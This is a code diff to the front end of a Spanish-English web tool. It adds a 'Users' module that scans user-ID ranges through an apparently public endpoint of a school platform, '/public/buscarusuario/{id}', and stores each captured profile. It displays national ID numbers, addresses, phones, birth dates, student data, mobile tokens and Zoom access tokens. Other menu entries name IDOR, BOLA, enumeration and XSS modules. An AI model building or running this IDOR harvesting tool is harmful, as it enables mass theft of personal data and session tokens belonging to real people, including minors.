@@ -443,6 +443,7 @@
     <button data-mod="students" class="locked"><span class="ico">03</span><span data-es="Mis estudiantes" data-en="My students">Mis estudiantes</span></button>
     <button data-mod="target_session" class="locked"><span class="ico">TS</span><span data-es="Sesión objetivo" data-en="Target session">Sesión objetivo</span></button>
     <div class="g" data-es="Acciones" data-en="Actions">Acciones</div>
+    <button data-mod="users" class="locked"><span class="ico">US</span><span data-es="Users (perfiles)" data-en="Users (profiles)">Users (perfiles)</span></button>
     <button data-mod="idor" class="locked"><span class="ico">04</span><span data-es="Ver usuario" data-en="Look up user">Ver usuario</span></button>
     <button data-mod="mobile" class="locked"><span class="ico">05</span><span data-es="Token móvil" data-en="Mobile token">Token móvil</span></button>
     <button data-mod="upload" class="locked"><span class="ico">06</span><span data-es="Subir avatar" data-en="Upload avatar">Subir avatar</span></button>
@@ -512,6 +513,7 @@
 
 <div id="mobile-bar">
   <button data-tab="home" class="sel"><span class="g">01</span><span>Inicio</span></button>
+  <button data-tab="users"><span class="g">US</span><span>Users</span></button>
   <button data-tab="idor"><span class="g">04</span><span>Usuario</span></button>
   <button data-tab="upload"><span class="g">06</span><span>Subir</span></button>
   <button data-tab="borrar"><span class="g">18</span><span>Borrar</span></button>
@@ -869,6 +871,151 @@ function renderHome() {
     $("#hm-raids").onclick = () => goModule("admin_raids");
     $("#hm-lock").onclick = () => goModule("lockdown");
   }
+}
+
+/* ── USERS VAULT + PROFILE PAGE ── */
+const FIELD_LABELS = {
+  id:"ID", cedulausu:"Cédula (CI)", nombresusu:"Nombre", apellidosusu:"Apellido",
+  login:"Login", emailusu:"Correo", telefonousu:"Teléfono", convencionalusu:"Teléfono convencional",
+  direccionusu:"Dirección", fecha_nacimientousu:"Fecha de nacimiento",
+  id_tipo_usuario:"Tipo de usuario", idperfil:"Perfil", id_departamento:"Departamento",
+  lugar_trabajousu:"Lugar de trabajo", direccion_trabajousu:"Dirección de trabajo",
+  ocupacionusu:"Ocupación", profesionusu:"Profesión", nivel_educacionusu:"Nivel de educación",
+  nacionalidadusu:"Nacionalidad", estado_civilusu:"Estado civil", sexousu:"Sexo",
+  last_change_password:"Último cambio de clave", estado:"Estado", observacionestado:"Observación estado",
+  token:"TOKEN MÓVIL", token_login:"Token login", zoom_access_token:"Zoom access token",
+  zoom_refresh_token:"Zoom refresh token", campos_extras:"Campos extras",
+  fecha_nacimientodes:"Fecha de nacimiento (estudiante)", nombresdes:"Nombre estudiante",
+  apellidosdes:"Apellido estudiante", cedulades:"Cédula estudiante", creado:"Creado",
+  created_at:"Creado", updated_at:"Actualizado", ultimo_acceso:"Último acceso",
+  id_nube_usu:"ID nube", id_destinatario:"ID destinatario", path:"Foto / path",
+  path_firma:"Path firma", firma_html:"Firma HTML", firma_encabezado:"Firma encabezado",
+  telefono_trabajousu:"Teléfono trabajo", tipo_familiar:"Tipo familiar",
+  tipo_familiar_otros:"Tipo familiar otros", vercuentatotalestudiante:"Ver cuenta total",
+  vistacorrecciontarea:"Vista corrección tarea", es_runachay:"Es Runachay",
+  acepto_terminos:"Aceptó términos", politica_privacidad:"Política privacidad",
+  vista_kardex:"Vista kardex", cumpleanos_activo:"Cumpleaños activo",
+  relacion_laboral:"Relación laboral", empresa:"Empresa", id_moodle:"ID Moodle",
+  api_verificado:"API verificada", sms_asignado:"SMS asignado", sincronizacionmovil:"Sincronización móvil",
+  idusuarioaccion:"Usuario acción", deleted_at:"Eliminado", nuevo:"Nuevo",
+};
+function calcAge(s) {
+  if (!s) return null;
+  const d = new Date(String(s).replace(" ", "T"));
+  if (isNaN(d.getTime())) return null;
+  const now = new Date();
+  let a = now.getFullYear() - d.getFullYear();
+  const m = now.getMonth() - d.getMonth();
+  if (m < 0 || (m === 0 && now.getDate() < d.getDate())) a--;
+  return a >= 0 && a < 130 ? a : null;
+}
+function esc(s) {
+  return String(s == null ? "" : s).replace(/[&<>"']/g,
+    c => ({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;","'":"&#39;"}[c]));
+}
+let USERS_CACHE = [];
+function renderUsers() {
+  panel.innerHTML =
+    sectionHint(T("Base persistente de todos los perfiles capturados por <code>/public/buscarusuario/{id}</code>. Pulsa cualquier fila para ver la ficha completa.",
+                  "Persistent store of every profile captured via <code>/public/buscarusuario/{id}</code>. Click any row for the full profile.")) +
+    `<div class="group" style="padding:12px">
+       <div class="row">
+         <div>${field(T("Desde ID","From ID"), `<input type="number" id="us-start" value="1" min="1">`)}</div>
+         <div>${field(T("Hasta ID","To ID"), `<input type="number" id="us-end" value="1" min="1">`)}</div>
+       </div>
+       <button class="btn green" id="us-scan">${T("ESCANEAR Y GUARDAR","SCAN & SAVE")}</button>
+     </div>` +
+    field(T("Buscar (ID, nombre, cédula, login)","Search (ID, name, CI, login)"),
+      `<input type="text" id="us-q" placeholder="Ej: 541">`) +
+    `<div class="btn-row"><button class="btn ghost sm" id="us-reload">${T("Actualizar lista","Refresh list")}</button></div>` +
+    `<div id="us-list" class="group" style="margin-top:12px"></div>` + resultBox();
+  const load = () => run(async () => {
+    const q = $("#us-q").value.trim();
+    const r = await api("/api/users" + (q ? "?q=" + encodeURIComponent(q) : ""), null, "GET");
+    if (!r.ok) return showError(r);
+    USERS_CACHE = r.users || [];
+    const box = $("#us-list");
+    if (!USERS_CACHE.length) {
+      box.innerHTML = `<div class="row-cell"><span class="cell-body">${T("Sin usuarios guardados. Escanea un ID o rango.","No saved users. Scan an ID or range.")}</span></div>`;
+      showResult(T("Total guardados: ","Total saved: ") + r.total);
+      return;
+    }
+    box.innerHTML = USERS_CACHE.map(u => `<div class="row-cell" data-uid="${u.id}" style="cursor:pointer">
+      <span class="cell-ico">${String(u.id).slice(0,4)}</span>
+      <span class="cell-body">
+        <span class="cell-title">#${u.id} · ${esc(u.nombre||"")} ${esc(u.apellido||"")}</span>
+        <span class="cell-sub">CI ${esc(u.cedula||"—")} · ${esc(u.login||"—")} · ${u.fields} campos</span>
+      </span>
+      ${u.has_token ? '<span class="tag bad">TOKEN</span>' : ""}
+    </div>`).join("");
+    box.querySelectorAll("[data-uid]").forEach(el => el.onclick = () => renderUserProfile(+el.dataset.uid));
+    showResult(T("Total guardados: ","Total saved: ") + r.total);
+  });
+  $("#us-reload").onclick = load;
+  $("#us-q").addEventListener("keydown", e => { if (e.key === "Enter") load(); });
+  $("#us-scan").onclick = () => run(async () => {
+    const start = +$("#us-start").value, end = +$("#us-end").value;
+    const r = await api("/api/users/scan", {start, end});
+    if (!r.ok) return showError(r);
+    showResult("ID " + start + ".." + end + "\n" + T("Guardados: ","Saved: ") + r.saved +
+      " · " + T("Fallidos: ","Failed: ") + r.failed + "\n" +
+      T("Total en base: ","Total in DB: ") + r.total + "\n\n" + pretty(r.samples));
+    toast(r.saved + " " + T("perfiles guardados","profiles saved"), "ok");
+    load();
+  }, T("Escaneando y guardando…","Scanning & saving…"));
+  load();
+}
+function renderUserProfile(uid) {
+  run(async () => {
+    const r = await api("/api/users/" + uid, null, "GET");
+    if (!r.ok) return showError(r);
+    const d = r.data || {};
+    const age = calcAge(d.fecha_nacimientousu);
+    const full = [
+      `${d.nombresusu||""} ${d.apellidosusu||""}`.trim() || ("#" + r.id),
+      [T("CI","ID"), d.cedulausu].join(": "),
+      age !== null ? T("Edad","Age") + ": " + age : "",
+      T("Nacimiento","Birth"), d.fecha_nacimientousu || "—",
+      T("Login","Login"), d.login || "—",
+    ].filter(Boolean).join("  ·  ");
+    title.textContent = T("Perfil","Profile") + " #" + r.id;
+    panel.innerHTML =
+      `<div class="btn-row" style="margin:0 0 12px"><button class="btn ghost sm" id="up-back">← ${T("Volver a Users","Back to Users")}</button></div>` +
+      `<div class="hero" style="border-color:rgba(10,132,255,.32)">
+         <h3>${esc(d.nombresusu||"")} ${esc(d.apellidosusu||"")} <span class="tag info">#${r.id}</span></h3>
+         <p>${esc(full)}</p>
+         <div class="btn-row">
+           <span class="tag ${age!==null?"ok":"warn"}">${T("Edad","Age")}: ${age!==null?age:"—"}</span>
+           <span class="tag info">${T("Nac.","Born")}: ${esc(d.fecha_nacimientousu||"—")}</span>
+           <span class="tag ${d.token?"bad":"warn"}">${d.token ? "TOKEN " + String(d.token).length : "SIN TOKEN"}</span>
+           <span class="tag ok">${Object.keys(d).length} ${T("campos","fields")}</span>
+         </div></div>` +
+      `<div class="group" style="padding:12px 14px">` +
+        `<div class="row-cell" style="font-weight:650">${T("Datos principales","Primary data")}</div>` +
+        [["id","ID"],["cedulausu","CI / Cédula"],["nombresusu","Nombre"],["apellidosusu","Apellido"],
+         ["login","Login"],["fecha_nacimientousu","Fecha de nacimiento"],
+         ["__age",T("Edad calculada","Calculated age")],["emailusu","Correo"],
+         ["telefonousu","Teléfono"],["convencionalusu","Teléfono convencional"],
+         ["direccionusu","Dirección"],["ocupacionusu","Ocupación"],["profesionusu","Profesión"],
+         ["nivel_educacionusu","Nivel de educación"],["nacionalidadusu","Nacionalidad"],
+         ["estado_civilusu","Estado civil"],["sexousu","Sexo"],
+         ["lugar_trabajousu","Lugar de trabajo"],["id_tipo_usuario","Tipo usuario"],
+         ["idperfil","Perfil"],["estado","Estado"],["last_change_password","Último cambio clave"],
+         ["representante","Representante / familiar"],["token","TOKEN MÓVIL"]].map(([k,label]) => {
+           const val = k === "__age" ? (age!==null?age+" " + T("años","years"):"—")
+             : k === "representante" ? [d.tipo_familiar, d.tipo_familiar_otros].filter(Boolean).join(" ") || "—"
+             : (d[k] == null || d[k] === "" ? "—" : String(d[k]));
+           return `<div class="row-cell">
+             <span class="cell-body"><span class="cell-title" style="font-size:12px;color:var(--muted)">${esc(label)}</span>
+             <span class="cell-sub" style="font-family:var(--mono);font-size:12px;color:${k==="token"?"var(--red)":"var(--text)"};word-break:break-all">${esc(val)}</span></span>
+           </div>`;
+         }).join("") +
+      `</div>` +
+      `<div class="card"><h3>${T("Todos los campos capturados","All captured fields")} <span class="tag info">${Object.keys(d).length}</span></h3>
+         <pre class="out" style="height:auto;max-height:520px">${esc(pretty(d, 30000))}</pre></div>` +
+      `<div class="hint" style="margin-top:10px">${T("Escaneado","Scanned")}: ${esc(r.scanned_at)} · ×${r.scan_count}</div>`;
+    $("#up-back").onclick = () => goModule("users");
+  }, T("Cargando perfil…","Loading profile…"));
 }
 
 /* ── modules ── */
@@ -1548,7 +1695,7 @@ function renderAdminRaids() {
 function renderLockdown() {
   if (!window.IS_ADMIN) return;
   const labels = {
-    students:"Mis estudiantes", target_session:"Sesión objetivo", idor:"Ver usuario", mobile:"Token móvil", upload:"Subir avatar",
+    students:"Mis estudiantes", users:"Users (perfiles)", target_session:"Sesión objetivo", idor:"Ver usuario", mobile:"Token móvil", upload:"Subir avatar",
     oracle:"Cédula", bulk:"Enumerar", mobile_bola:"Comparar estudiantes", comms:"Bandeja",
     dece:"DECE", dece_dir:"Directorio", xss:"Texto reflejado", route_xss:"Enlace con código",
     debug:"Debug", headers:"Cabeceras", fingerprint:"Fingerprint", fp_special:"Fingerprint Special", borrar:"Borrar avatares",
@@ -2008,6 +2155,7 @@ const MODULES = {
   home: renderHome,
   status: renderStatus,
   students: renderStudents,
+  users: renderUsers,
   target_session: renderTargetSession,
   idor: renderIdor,
   mobile: renderMobile,
